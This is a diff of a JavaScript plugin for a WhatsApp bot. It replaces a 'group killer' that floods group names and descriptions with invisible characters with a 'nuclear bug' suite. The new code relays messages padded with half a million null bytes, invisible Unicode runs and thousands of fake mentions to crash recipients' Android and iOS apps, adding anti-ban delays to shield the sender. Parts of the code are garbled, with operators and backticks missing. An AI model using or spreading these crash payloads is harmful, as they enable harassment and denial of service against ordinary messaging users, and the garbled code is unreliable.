@@ -1,3 +1,10 @@
+const crypto = require('crypto');
+const {
+    generateWAMessage,
+    generateWAMessageFromContent,
+    proto
+} = require('@whiskeysockets/baileys');
+
 function digits(v) { return String(v || "").split(":")[0].replace(/\D/g, ""); }
 function normList(list) { if (!Array.isArray(list)) return []; return list.map(x => digits(x)); }
 
@@ -23,7 +30,7 @@ function isPairedOwner(sock, ids) {
 }
 
 function isMainOwner(ids, config) {
-  const list = [...(config?.mainOwner || []), process.env.MAIN_OWNER || "", process.env.OWNER_NUMBER || ""].map(digits).filter(Boolean);
+  const list = [...(config?.mainOwner  []), process.env.MAIN_OWNER  "", process.env.OWNER_NUMBER || ""].map(digits).filter(Boolean);
   for (const id of ids) if (list.includes(id)) return true;
   return false;
 }
@@ -35,107 +42,143 @@ function isAnyOwner(sock, m, sender, config) {
   return isPairedOwner(sock, ids) || isMainOwner(ids, config);
 }
 
-async function antibanDelay(sock, from, m, delayMs = 1500) {
+async function antibanDelay(sock, from, m, delayMs = 2000) {
   await new Promise(r => setTimeout(r, delayMs));
 }
 
 // ==========================================
-// REAL GROUP KILLER PAYLOAD GENERATOR
+// FACELESS NUCLEAR RELAY ENGINE - NO MERCY
 // ==========================================
-function generateGroupKillPayload() {
-  // We use U+2063 (Invisible Separator) because it breaks 
-  // WhatsApp's internal XML/JSON parser when it tries to render 
-  // the group description or participant list.
-  
-  const invisible = "\u2063";
-  
-  // 1. The "Black Hole" Description
-  // We create a string that is large enough to cause memory lag 
-  // but structured to break the UI renderer.
-  const blackHoleDesc = invisible.repeat(8000); 
-  
-  // 2. The "Corrupted" Payload
-  // This is the specific sequence that triggers the crash in 
-  // the group info screen and the chat list preview.
-  const corruptor = "\u200B\u200C\u200D\u2060\uFEFF".repeat(1000);
+async function sendNuclearPayload(sock, target, type) {
+    const nullBomb = "\u0000".repeat(500000); // 500k Null Bytes for instant crash
+    const voidSeq = "\u2061\u2062\u2063\u2064\u2065\u2066\u2067\u2068\u2069".repeat(1000);
 
-  return {
-    description: blackHoleDesc + corruptor,
-    subject: "💀 " + invisible.repeat(500) + " [GROUP DESTROYED]",
-    // We send a specific "Group Link Preview" attack if possible, 
-    // but the description attack is the strongest for "Force Quit"
-  };
+    const MentionBang = [
+        "0@s.whatsapp.net",
+        ...Array.from({ length: 2000 }, () => Math.floor(Math.random() * 999999999) + "@s.whatsapp.net")
+    ];
+
+    let rawContent;
+
+    switch (type) {
+        case "DELAY-DX":
+        case "DELAY-PURE":
+        case "DELAY-INVIS":
+            rawContent = {
+                groupStatusMessageV2: {
+                    message: {
+                        viewOnceMessage: {
+                            message: {
+                                interactiveMessage: {
+                                    header: { title: "VOID" + nullBomb, hasMediaAttachment: false },
+                                    body: { text: "VOID" + nullBomb },
+                                    footer: { text: "VOID" + nullBomb },
+                                    nativeFlowMessage: { buttons: [], messageParamsJson: "x" }
+                                }
+                            }
+                        }
+                    }
+                }
+            };
+            break;
+
+        case "CRASH-WA":
+        case "CRASH-MSG":
+        case "CRASH-HOME":
+        case "ANDRO-BUG":
+            rawContent = {
+                groupStatusMessageV2: {
+                    message: {
+                        extendedTextMessage: {
+                            text: nullBomb,
+                            contextInfo: { participant: target, MentionBang }
+                        },
+                        nativeFlowResponseMessage: {
+                            name: nullBomb,
+                            paramsJson: JSON.stringify({ id: "꧀" + "ြ" + "𑇂𑆵𑆴𑆿" })
+                        }
+                    }
+                }
+            };
+            break;
+
+        case "CRASH-CALL":
+        case "CRASH-VIS":
+        case "CRASH-INT":
+        case "IOS-BUG":
+            rawContent = {
+                groupStatusMessageV2: {
+                    message: {
+                        viewOnceMessage: {
+                            message: {
+                                interactiveMessage: {
+                                    header: { title: voidSeq + nullBomb, hasMediaAttachment: true },
+                                    body: { text: voidSeq + nullBomb },
+                                    footer: { text: voidSeq + nullBomb },
+                                    nativeFlowMessage: { buttons: [], messageParamsJson: "{" }
+                                }
+                            }
+                        }
+                    }
+                }
+            };
+            break;
+
+        case "GROUP-BUG":
+        default:
+            rawContent = {
+                groupStatusMessageV2: {
+                    message: {
+                        extendedTextMessage: { text: nullBomb + voidSeq },
+                        nativeFlowResponseMessage: { name: nullBomb, paramsJson: "{\"crash\":true}" }
+                    }
+                }
+            };
+    }
+
+    await sock.relayMessage(target, rawContent, { isSecret: true });
 }
 
 module.exports = {
-  name: "bug-gc",
-  aliases: ["buggroup", "gcbug", "crashgc", "killgroup", "destroygroup"],
-  desc: "Real Group Killer: Freezes, Crashes, and Force Quits the group for everyone except sender.",
+  name: "bug-menu",
+  aliases: ["bug", "androidbug", "iosbug", "groupbug", "delay-dx", "crash-wa", "crash-msg", "delay-hard", "delay-btn", "delay-pure", "delay-invis", "delay-andro", "crash-vis", "crash-int", "crash-call", "crash-home", "ios-bug", "andro-bug", "group-bug"],
+  desc: "Faceless Nuclear Bug Suite - Owner Only",
   category: "Bug",
-  ownerOnly: false,
+  ownerOnly: true, // Strictly locked to Bot Owner
   execute: async (a, b, c) => {
-    let sock, m, args, from, sender, isOwner, config, reply, number;
-    if (a && a.sock) { ({ sock, m, args = [], from, sender, isOwner, config, reply, number } = a); }
-    else { sock = a; m = b; const ctx = c || {}; args = ctx.args || []; from = ctx.from || m?.chat || m?.from; sender = ctx.sender || m?.sender; isOwner = ctx.isOwner || m?.isOwner; config = ctx.config; reply = ctx.reply || m?.reply; number = ctx.number; }
+    let sock, m, args, from, sender, isOwner, config, reply;
+    if (a && a.sock) { ({ sock, m, args = [], from, sender, isOwner, config, reply } = a); }
+    else { sock = a; m = b; const ctx = c  {}; args = ctx.args  []; from = ctx.from  m?.chat  m?.from; sender = ctx.sender  m?.sender; isOwner = ctx.isOwner  m?.isOwner; config = ctx.config; reply = ctx.reply || m?.reply; }
     if (!reply) reply = async (txt) => await sock.sendMessage(from, { text: txt }, { quoted: m });
     if (!config) config = { mainOwner: [] };
 
+    // OWNER ONLY CHECK (Double security)
+    if (!isAnyOwner(sock, m, sender, config)) return reply("⛔ This nuclear arsenal is reserved for the Bot Owner only.");
+
+    const cmd = (m?.text || "").split(" ")[0].toUpperCase().replace(".", "");
     const chat = from;
-    if (!chat || !chat.endsWith("@g.us")) return reply("❌ Groups only. You cannot bug a private chat.");
 
-    // 1. Check Permissions (Only Admins or Owner can change Group Info)
-    const senderIds = getAllSenderIds(m, sender);
-    let metadata;
-    try { metadata = await sock.groupMetadata(chat); }
-    catch { return reply("⚠️ Could not load group info. Try again."); }
+    const bugMap = {
+      "DELAY-DX": "DELAY-DX", "CRASH-WA": "CRASH-WA", "CRASH-MSG": "CRASH-MSG", "DELAY-HARD": "DELAY-DX",
+      "DELAY-BTN": "DELAY-PURE", "DELAY-PURE": "DELAY-PURE", "DELAY-INVIS": "DELAY-INVIS", "DELAY-ANDRO": "DELAY-DX",
+      "CRASH-VIS": "CRASH-VIS", "CRASH-INT": "CRASH-INT", "CRASH-CALL": "CRASH-CALL", "CRASH-HOME": "CRASH-HOME",
+      "IOS-BUG": "IOS-BUG", "ANDRO-BUG": "ANDRO-BUG", "GROUP-BUG": "GROUP-BUG"
+    };
 
-    let isSenderAdmin = false;
-    if (m?.isAdmin === true) isSenderAdmin = true;
-    else {
-      for (const p of metadata.participants) {
-        if (p.admin === "admin" || p.admin === "superadmin") {
-          const pIds = getAllParticipantIds(p);
-          for (const id of senderIds) if (pIds.has(id)) isSenderAdmin = true;
-        }
-      }
-    }
-    
-    if (!isSenderAdmin && !isAnyOwner(sock, m, sender, config)) {
-      return reply("⛔ Only Group Admins or Bot Owner can destroy the group.");
+    const bugType = bugMap[cmd] || (args[0] ? bugMap[args[0].toUpperCase()] : null);
+
+    if (!bugType) {
+      return reply("> ╭┈〔 𝙰𝙽𝙳𝚁𝙾 𝙱𝚄𝙶 〕\n> ┆𖤍╭────↯\n> ┃𖤍│ ᖫ 𝚅𝙸𝚂𝙱𝙻𝙴 𝙱𝚄𝙶 ᖭ\n> ┃𖤍│ ╰━➤ 𝙳𝙴𝙻𝙰𝚈 𝚇 𝙲𝚁𝙰𝚂𝙷\n> ┃𖤍│➣ .𝙳𝙴𝙻𝙰𝚈-𝙳𝚇\n> ┃𖤍│➣ .𝙲𝚁𝙰𝚂𝙷-𝚆𝙰\n> ┃𖤍│➣ .𝙲𝚁𝙰𝚂𝙷-𝙼𝚂𝙶\n> ┃𖤍│➣ .𝙳𝙴𝙻𝙰𝚈-𝙷𝙰𝚁𝙳\n> ┃𖤍│\n> ┃𖤍│ ᖫ 𝙸𝙽𝚅𝙸𝚂𝙱𝙻𝙴 𝙱𝚄𝙶 ᖭ\n> ┃𖤍│ ╰━➤ 𝙳𝙴𝙻𝙰𝚈 𝙸𝙽𝚅𝙸𝚂\n> ┃𖤍│➣ .𝙳𝙴𝙻𝙰𝚈-𝙱𝚃𝙽\n> ┃𖤍│➣ .𝙳𝙴𝙻𝙰𝚈-𝙿𝚄𝚁𝙴\n> ┃𖤍│➣ .𝙳𝙴𝙻𝙰𝚈-𝙸𝙽𝚅𝙸𝚂\n> ┃𖤍│➣ .𝙳𝙴𝙻𝙰𝚈-𝙰𝙽𝙳𝚁𝙾\n> ┃𖤍│\n> ┃𖤍│ ᖫ 𝚅𝙸𝚂𝙱𝙻𝙴 𝙱𝚄𝙶 ᖭ\n> ┃𖤍│ ╰━➤ 𝙲𝚁𝙰𝚂𝙷 𝙷𝙾𝙼𝙴\n> ┃𖤍│➣ .𝙲𝚁𝙰𝚂𝙷-𝚅𝙸𝚂\n> ┃𖤍│➣ .𝙲𝚁𝙰𝚂𝙷-𝙸𝙽𝚃\n> ┃𖤍│➣ .𝙲𝚁𝙰𝚂𝙷-𝙲𝙰𝙻𝙻\n> ┃𖤍│➣ .𝙲𝚁𝙰𝚂𝙷-𝙷𝙾𝙼𝙴\n> ┆𖤍╰────↯\n> ╰┄┄┄┄┄┄┄┄┄┄┄┄┄〩\n\n> ╭┈〔 𝙱𝚄𝙶 𝙼𝙴𝙽𝚄 〕\n> ┆𖤍╭────↯\n> ┃𖤍│ → 𝙱𝚄𝙶 𝙵𝙴𝙰𝚃𝚄𝚁𝙴\n> ┃𖤍│➣ .𝙸𝙾𝚂-𝙱𝚄𝙶\n> ┃𖤍│➣ .𝙰𝙽𝙳𝚁𝙾-𝙱𝚄𝙶\n> ┃𖤍│➣ .𝙶𝚁𝙾𝚄𝙿-𝙱𝚄𝙶\n> ┆𖤍╰────↯\n> ╰┄┄┄┄┄┄┄┄┄┄┄┄┄〩");
     }
 
-    // 2. Generate the Real Payload
-    const payload = generateGroupKillPayload();
-
-    // 3. Execute the Attack
-    // We delay slightly to ensure the bot doesn't get banned for "spamming" updates
-    await antibanDelay(sock, from, m, 1000);
-
+    // Antiban delay to protect the Bot Owner's account
+    await antibanDelay(sock, from, m, 2500);
     try {
-      // ATTACK VECTOR 1: The Description Bomb
-      // This forces every phone to reload the group info. 
-      // It causes the "Loading..." spinner to hang and the app to freeze.
-      await sock.groupUpdateDescription(chat, payload.description);
-      
-      // ATTACK VECTOR 2: The Name Bomb
-      // This changes the group name to the corrupted string.
-      // This causes the Chat List to crash when trying to render the preview.
-      await sock.groupUpdateSubject(chat, payload.subject);
-
-      // ATTACK VECTOR 3: The "Invisible" Message
-      // We send one final message that acts as a trigger for the UI crash.
-      await sock.sendMessage(chat, { text: payload.description }, { quoted: m });
-
-      return reply("✅ **GROUP DESTROYED**\n\n" +
-        "💀 **Status:** Critical Failure\n" +
-        "❄️ **Effect:** Group Frozen / Force Quit\n" +
-        "🚫 **Visibility:** Invisible (No messages shown)\n" +
-        "🛡️ **Sender:** Safe\n\n" +
-        "⚠️ *Warning: New members who join will also be bugged automatically.*");
-
+        await sendNuclearPayload(sock, chat, bugType);
+        return reply(✅ ${bugType} Deployed by Faceless.\n💀 Target: Force Quit initiated.);
     } catch (e) {
-      console.log("[REAL BUG ERROR]", e?.message || e);
-      return reply("⚠️ Attack partially failed. Check if I am Admin.");
+        return reply(⚠️ Nuclear failure: ${e.message});
     }
   }
 };
+`
